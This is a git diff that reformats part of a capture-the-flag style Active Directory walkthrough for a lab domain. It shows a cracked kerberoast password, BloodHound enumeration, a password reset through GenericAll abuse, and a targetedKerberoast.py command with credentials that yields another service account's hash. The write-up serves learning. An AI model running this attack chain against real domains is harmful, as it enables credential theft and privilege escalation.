@@ -28,10 +28,10 @@ first attack we try out is kerberoasting, cause we already have creds. we got a 
 we cracked the tgs hash for user `alt.svc`
 
 ```
-babygirl1
+alt.svc:babygirl1
 ```
 
->data collection with bloodhound 
+- Domain data collection and analysis with bloodhound 
 
 ```shell
 ┌──(n16hth4wk㉿n16hth4wk-sec)-[~/Documents/HackSmarter/Arasaka]
@@ -57,10 +57,11 @@ INFO: Done in 00M 52S
 INFO: Compressing output into 20261202093120_bloodhound.zip
 ```
 
-![[Pasted image 20261202095104.png]]
-we can see user `alt.svc` has GenericAll acl abuse right on user `yorinobu`
+<img width="1738" height="941" alt="image" src="https://github.com/user-attachments/assets/f9450d76-0f10-4f0b-873b-9bdabd13a2c1" />
 
->Abusing GenericWrite ACL 
+When analyzing with bloodhound searching for ACLs, we can see user `alt.svc` has GenericAll acl abuse right on user `yorinobu`
+
+- Abusing GenericWrite ACL 
 
 ```shell
 ┌──(n16hth4wk㉿n16hth4wk-sec)-[~/Documents/HackSmarter/Arasaka]
@@ -72,21 +73,24 @@ we can see user `alt.svc` has GenericAll acl abuse right on user `yorinobu`
 SMB         10.0.23.89      445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:hacksmarter.local) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
 SMB         10.0.23.89      445    DC01             [+] hacksmarter.local\Yorinobu:newP@ssword2026
 ```
-first we change the password for user `Yorinobu` and we authenticate successfully
+first we change the password for user `Yorinobu` and we authenticate successfully.
 
 
->Further Analysis
+- Further Analysis
 
-![[Pasted image 20261202095614.png]]
-we can see `yorinobu` has genericwrite acl abuse on `soulkiller.svc`
+<img width="1442" height="539" alt="image" src="https://github.com/user-attachments/assets/934183eb-7de3-4f89-bb1e-cf6a764c95df" />
 
->Abusing GenericWrite 
+we can see `yorinobu` has genericwrite acl abuse on `soulkiller.svc`.
+
+- Abusing GenericWrite 
 
 ```
 python /home/n16hth4wk/Documents/AD-Tools/targetedKerberoast/targetedKerberoast.py -v -d 'hacksmarter.local' -u 'Yorinobu' -p 'newP@ssword2026' --dc-ip 10.0.23.89
 ```
 
-![[Pasted image 20261202100213.png]]
+<img width="2560" height="475" alt="image" src="https://github.com/user-attachments/assets/a5ae4254-e7e0-4a34-879e-db6910351dde" />
+
+using targetedkerberoast.py, we got user `soulkiller.svc` krb5tgs hash which we can crack offline.
 
 ```bash
 ┌──(venv)─(n16hth4wk㉿n16hth4wk-sec)-[~/Documents/HackSmarter/Arasaka]
